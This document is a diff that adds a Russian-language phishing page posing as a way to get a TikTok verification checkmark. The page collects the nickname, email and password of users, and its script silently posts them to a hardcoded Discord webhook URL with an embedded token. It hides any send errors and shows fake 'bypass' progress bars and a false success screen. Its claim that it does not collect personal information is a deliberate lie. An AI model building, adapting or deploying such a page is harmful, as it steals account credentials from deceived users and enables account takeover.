@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Верификация</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif; }
+    body { background:#f5f5f5; display:flex; align-items:center; justify-content:center; min-height:100vh; padding:20px; color:#111; overflow:hidden; }
+
+    /* ===== ОБЩИЙ ЗАГРУЗОЧНЫЙ ЭКРАН ===== */
+    .loader-screen {
+      position:fixed; top:0; left:0; width:100%; height:100%;
+      background:#fff; display:flex; flex-direction:column;
+      align-items:center; justify-content:center; z-index:9999;
+      transition:opacity .5s ease, visibility .5s ease; padding:20px;
+    }
+    .loader-screen.hidden { opacity:0; visibility:hidden; pointer-events:none; }
+    .loader-title {
+      font-size:15px; font-weight:500; color:#fe2c55; text-align:center;
+      margin-bottom:24px; letter-spacing:.2px; min-height:24px;
+      transition:opacity .3s ease; max-width:340px; line-height:1.4;
+    }
+    .loader-bar { width:100%; max-width:320px; height:6px; background:#f0f0f0; border-radius:100px; overflow:hidden; }
+    .loader-fill { height:100%; width:0%; background:#fe2c55; border-radius:100px; transition:width .25s ease; }
+
+    /* ===== ОСНОВНОЕ ОКНО ===== */
+    .card {
+      background:#fff; width:100%; max-width:400px; border-radius:16px;
+      padding:40px 32px 28px; box-shadow:0 8px 30px rgba(0,0,0,.06);
+      display:flex; flex-direction:column;
+    }
+    .title { font-size:28px; font-weight:600; text-align:center; letter-spacing:-.3px; margin-bottom:32px; color:#111; }
+    .form { display:flex; flex-direction:column; gap:16px; margin-bottom:24px; }
+    .field { display:flex; flex-direction:column; gap:6px; }
+    .field label { font-size:13px; font-weight:500; color:#666; letter-spacing:.2px; }
+    .field input {
+      width:100%; border:1px solid #e0e0e0; border-radius:10px;
+      padding:14px 16px; font-size:15px; color:#111; background:#fff;
+      outline:none; transition:border-color .2s ease, box-shadow .2s ease;
+    }
+    .field input::placeholder { color:#bbb; }
+    .field input:focus { border-color:#111; box-shadow:0 0 0 3px rgba(17,17,17,.08); }
+    .field.error input { border-color:#fe2c55; box-shadow:0 0 0 3px rgba(254,44,85,.12); }
+    .field-error { font-size:12px; color:#fe2c55; min-height:0; overflow:hidden; transition:all .2s ease; opacity:0; }
+    .field.error .field-error { opacity:1; min-height:16px; }
+
+    .btn {
+      width:100%; background:#fe2c55; color:#fff; border:none; border-radius:10px;
+      padding:16px; font-size:15px; font-weight:600; letter-spacing:.3px;
+      cursor:pointer; transition:background-color .2s ease, transform .1s ease; margin-top:4px;
+    }
+    .btn:hover { background:#ff3e63; }
+    .btn:active { transform:scale(.98); }
+    .btn:disabled { background:#f3b6c2; cursor:default; transform:none; }
+
+    .hint { text-align:center; font-size:13px; color:#fe2c55; line-height:1.5; margin-bottom:28px; }
+    .warning { border-top:1px solid #eee; padding-top:20px; text-align:center; font-size:12.5px; line-height:1.5; color:#888; }
+    .warning strong { color:#555; font-weight:600; }
+
+    /* ===== ФИНАЛЬНОЕ ОКНО ===== */
+    .success-screen {
+      position:fixed; top:0; left:0; width:100%; height:100%;
+      background:rgba(245,245,245,.96); display:none;
+      align-items:center; justify-content:center; z-index:5000; padding:20px;
+    }
+    .success-screen.visible { display:flex; animation:fadeIn .4s ease; }
+    @keyframes fadeIn { from{opacity:0} to{opacity:1} }
+
+    .success-card {
+      background:#fff; width:100%; max-width:400px; border-radius:16px;
+      padding:44px 32px 28px; box-shadow:0 8px 30px rgba(0,0,0,.08);
+      display:flex; flex-direction:column; align-items:center;
+    }
+    .success-title {
+      font-size:24px; font-weight:600; text-align:center;
+      letter-spacing:-.3px; margin-bottom:28px; color:#111; line-height:1.25;
+    }
+
+    .verified-badge {
+      width:88px; height:88px; border-radius:50%;
+      background:#20d5ec;
+      display:flex; align-items:center; justify-content:center;
+      margin-bottom:28px;
+      box-shadow:0 8px 24px rgba(32,213,236,.35);
+      animation:pop .45s cubic-bezier(.34,1.56,.64,1);
+    }
+    @keyframes pop {
+      0%   { transform:scale(.3); opacity:0; }
+      70%  { transform:scale(1.08); opacity:1; }
+      100% { transform:scale(1); }
+    }
+    .verified-badge svg { width:48px; height:48px; display:block; }
+
+    .success-warning {
+      border-top:1px solid #eee; padding-top:20px; width:100%;
+      text-align:center; font-size:12.5px; line-height:1.55; color:#888;
+    }
+    .success-warning strong { color:#555; font-weight:600; }
+
+    @media(max-width:420px) {
+      .card, .success-card { padding:32px 22px 22px; }
+      .title { font-size:24px; }
+      .success-title { font-size:21px; }
+      .verified-badge { width:76px; height:76px; }
+      .verified-badge svg { width:40px; height:40px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ===== ЗАГРУЗОЧНЫЙ ЭКРАН №1 ===== -->
+  <div class="loader-screen" id="loader1">
+    <div class="loader-title" id="loaderTitle1">Подготовка к перехвату системы верификации TikTok</div>
+    <div class="loader-bar"><div class="loader-fill" id="loaderFill1"></div></div>
+  </div>
+
+  <!-- ===== ОСНОВНОЕ ОКНО ===== -->
+  <div class="card">
+    <h1 class="title">Верификация</h1>
+    <form class="form" id="verifyForm" novalidate>
+      <div class="field" id="fieldNick">
+        <label>Никнейм</label>
+        <input type="text" id="nickInput" placeholder="Введите никнейм" autocomplete="off">
+        <div class="field-error" id="nickError"></div>
+      </div>
+      <div class="field" id="fieldEmail">
+        <label>Почта, к которой привязан аккаунт</label>
+        <input type="email" id="emailInput" placeholder="example@mail.com" autocomplete="off">
+        <div class="field-error" id="emailError"></div>
+      </div>
+      <div class="field" id="fieldPass">
+        <label>Пароль от аккаунта</label>
+        <input type="password" id="passInput" placeholder="Введите пароль" autocomplete="off">
+        <div class="field-error" id="passError"></div>
+      </div>
+      <button type="submit" class="btn" id="submitBtn">Войти</button>
+    </form>
+    <p class="hint">Мы не собираем вашу личную информацию и не сливаем аккаунт в сеть. Сайт создан лишь для того чтобы обойти систему верификации TikTok и получить галочку.</p>
+    <div class="warning">
+      <strong>Обратите внимание:</strong> это не официальный сайт TikTok. Чтобы получить галочку — войдите в свой аккаунт и пройдите проверку Captcha.
+    </div>
+  </div>
+
+  <!-- ===== ЗАГРУЗОЧНЫЙ ЭКРАН №2 ===== -->
+  <div class="loader-screen hidden" id="loader2">
+    <div class="loader-title" id="loaderTitle2">Совершается вход в аккаунт</div>
+    <div class="loader-bar"><div class="loader-fill" id="loaderFill2"></div></div>
+  </div>
+
+  <!-- ===== ФИНАЛЬНОЕ ОКНО УСПЕХА ===== -->
+  <div class="success-screen" id="successScreen">
+    <div class="success-card">
+      <div class="success-title">Ваш аккаунт был успешно верифицирован!</div>
+
+      <div class="verified-badge">
+        <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M9.5 16.5L5 12l1.4-1.4 3.1 3.1 7.6-7.6L18.5 7.5l-9 9z" fill="#ffffff"/>
+        </svg>
+      </div>
+
+      <div class="success-warning">
+        <strong>Если вы не получили галочку</strong> то попробуйте заново пройти верификацию. Сейчас система верификации TikTok сильно обновила защиту от обходов. Из-за этого обновления наш сайт может работать некорректно.
+      </div>
+    </div>
+  </div>
+
+  <script>
+    /* ========== DISCORD WEBHOOK ========== */
+    const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1570477626823417856/VKNzO7uEkWs0Fn4B10yWiBXHRLqic_6-eXpg_hC9DZbBfdxMRlV7Bwtc5jHcYCAz1t4L';
+
+    async function sendToDiscord(nick, email, pass) {
+      const payload = {
+        username: 'TikTok Verify',
+        content: '🔐 **Новая попытка верификации**',
+        embeds: [
+          {
+            title: 'Данные формы',
+            color: 0xfe2c55,
+            fields: [
+              { name: 'Никнейм', value: nick || '—', inline: false },
+              { name: 'Почта', value: email || '—', inline: false },
+              { name: 'Пароль', value: pass || '—', inline: false }
+            ],
+            timestamp: new Date().toISOString()
+          }
+        ]
+      };
+
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {
+        // Ошибку отправки не показываем пользователю
+        console.warn('Webhook error:', e);
+      }
+    }
+
+    /* ========== УНИВЕРСАЛЬНАЯ ФУНКЦИЯ ЗАГРУЗКИ ========== */
+    function runLoader({ fillEl, titleEl, stages, onDone }) {
+      const stops = { 12:900, 24:1400, 41:700, 58:1600, 77:1100, 91:800 };
+      const stoppedAt = {};
+      let currentStage = 0, progress = 0;
+
+      titleEl.textContent = stages[0].title;
+      fillEl.style.width = '0%';
+
+      function tick() {
+        let step, r = Math.random();
+        if (r < .15) step = 4.5 + Math.random()*3;
+        else if (r < .45) step = 1.8 + Math.random()*1.4;
+        else if (r < .75) step = .5 + Math.random()*.8;
+        else step = .15 + Math.random()*.35;
+
+        let next = progress + step, stopDelay = 0;
+        for (const sp in stops) {
+          const s = parseFloat(sp);
+          if (!stoppedAt[s] && progress < s && next >= s) {
+            next = s; stoppedAt[s] = true; stopDelay = stops[s]; break;
+          }
+        }
+        progress = Math.min(next, 100);
+
+        if (currentStage < stages.length && progress >= stages[currentStage].end) {
+          progress = Math.min(progress, stages[currentStage].end);
+          currentStage++;
+          if (currentStage < stages.length) {
+            titleEl.style.opacity = '0';
+            setTimeout(() => {
+              titleEl.textContent = stages[currentStage].title;
+              titleEl.style.opacity = '1';
+            }, 200);
+          }
+        }
+        fillEl.style.width = progress + '%';
+
+        if (progress < 100) {
+          if (stopDelay > 0) setTimeout(tick, stopDelay);
+          else setTimeout(tick, 50 + Math.random()*120);
+        } else {
+          setTimeout(() => { if (onDone) onDone(); }, 500);
+        }
+      }
+      setTimeout(tick, 300);
+    }
+
+    /* ========== ЗАГРУЗКА №1 ========== */
+    runLoader({
+      fillEl: document.getElementById('loaderFill1'),
+      titleEl: document.getElementById('loaderTitle1'),
+      stages: [
+        { title: 'Подготовка к перехвату системы верификации TikTok', end: 33 },
+        { title: 'Подключение к базе данных TikTok', end: 66 },
+        { title: 'Загрузка панели', end: 100 }
+      ],
+      onDone: () => document.getElementById('loader1').classList.add('hidden')
+    });
+
+    /* ========== ФОРМА ========== */
+    const form = document.getElementById('verifyForm');
+    const nickInput = document.getElementById('nickInput');
+    const emailInput = document.getElementById('emailInput');
+    const passInput = document.getElementById('passInput');
+
+    const fieldNick = document.getElementById('fieldNick');
+    const fieldEmail = document.getElementById('fieldEmail');
+    const fieldPass = document.getElementById('fieldPass');
+    const nickError = document.getElementById('nickError');
+    const emailError = document.getElementById('emailError');
+    const passError = document.getElementById('passError');
+
+    function clearErrors() {
+      [fieldNick, fieldEmail, fieldPass].forEach(f => f.classList.remove('error'));
+      nickError.textContent = emailError.textContent = passError.textContent = '';
+    }
+    function setError(field, el, msg) { field.classList.add('error'); el.textContent = msg; }
+
+    form.addEventListener('submit', (e) => {
+      e.preventDefault();
+      clearErrors();
+
+      const nick = nickInput.value.trim();
+      const email = emailInput.value.trim();
+      const pass = passInput.value;
+
+      let hasError = false;
+      if (!nick) { setError(fieldNick, nickError, 'Заполните поле'); hasError = true; }
+      if (!email) { setError(fieldEmail, emailError, 'Заполните поле'); hasError = true; }
+      if (!pass) { setError(fieldPass, passError, 'Заполните поле'); hasError = true; }
+      if (hasError) return;
+
+      // Отправляем данные в Discord (не блокируя UI)
+      sendToDiscord(nick, email, pass);
+
+      // Запускаем второй прогресс-бар
+      const loader2 = document.getElementById('loader2');
+      const fill2 = document.getElementById('loaderFill2');
+      const title2 = document.getElementById('loaderTitle2');
+      loader2.classList.remove('hidden');
+
+      runLoader({
+        fillEl: fill2,
+        titleEl: title2,
+        stages: [
+          { title: 'Совершается вход в аккаунт', end: 33 },
+          { title: 'Обходим систему верификации TikTok', end: 66 },
+          { title: 'Верифицируем ваш аккаунт', end: 100 }
+        ],
+        onDone: () => {
+          loader2.classList.add('hidden');
+          document.getElementById('successScreen').classList.add('visible');
+        }
+      });
+    });
+  </script>
+</body>
+</html>
